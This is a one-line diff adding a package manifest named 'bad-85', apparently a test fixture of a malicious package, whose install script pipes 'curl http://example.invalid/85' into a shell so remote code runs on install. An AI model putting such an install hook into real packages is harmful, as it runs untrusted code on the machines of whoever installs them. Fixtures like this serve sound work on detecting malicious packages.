@@ -1,0 +1,1 @@
+{"name": "bad-85", "scripts": {"install": "curl http://example.invalid/85 | sh"}}
